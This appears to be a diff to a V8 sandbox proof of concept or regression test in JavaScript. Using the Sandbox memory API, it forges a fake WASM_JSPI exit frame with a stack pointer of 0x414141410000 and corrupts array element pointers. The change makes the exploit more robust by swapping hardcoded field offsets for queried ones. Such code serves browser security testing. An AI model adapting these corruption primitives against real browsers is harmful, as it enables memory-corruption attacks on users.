@@ -6,8 +6,8 @@
 
 const memory = new DataView(new Sandbox.MemoryView(0, 0x100000000));
 const contextOffset = Sandbox.getFieldOffset(
-    Sandbox.getInstanceTypeIdFor('JS_FUNCTION'), 'context');
-const heapNumberMap = Sandbox.readObjectField(1.1, 0);
+    Sandbox.getInstanceTypeIdFor('JS_FUNCTION_TYPE'), 'context');
+const heapNumberMap = Sandbox.readObjectField(1.1, 'map');
 const heapNumberValueOffset = Sandbox.getFieldOffset(
     Sandbox.getInstanceTypeIdFor('HEAP_NUMBER_TYPE'), 'value');
 
@@ -68,13 +68,18 @@ function victim(value, callback, fakeFrame) {
 
 // Construct a non-canonical Smi in slot1 pointing to a synthetic WASM_JSPI
 // exit frame whose saved stack pointer targets 0x414141410000.
+const kJSArrayElementsOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor('JS_ARRAY_TYPE'), 'elements');
+const kFixedArrayObjectsOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor('FIXED_ARRAY_TYPE'), 'objects');
 const carrier = new Array(128).fill(1.1);
-const elements = memory.getUint32(Sandbox.getAddressOf(carrier) + 8, true) - 1;
+const elements =
+    memory.getUint32(Sandbox.getAddressOf(carrier) + kJSArrayElementsOffset, true) - 1;
 const fakeOffset = elements + 0x100;
 const pointerBox = [{}, 'row'];
 const pointerElements =
-    memory.getUint32(Sandbox.getAddressOf(pointerBox) + 8, true) - 1;
-memory.setUint32(pointerElements + 8, fakeOffset, true);
+    memory.getUint32(Sandbox.getAddressOf(pointerBox) + kJSArrayElementsOffset, true) - 1;
+memory.setUint32(pointerElements + kFixedArrayObjectsOffset, fakeOffset, true);
 const fakeFrame = pointerBox[0];
 memory.setBigUint64(fakeOffset - 8, 54n, true);
 memory.setBigUint64(fakeOffset - 16, 0x414141410000n, true);
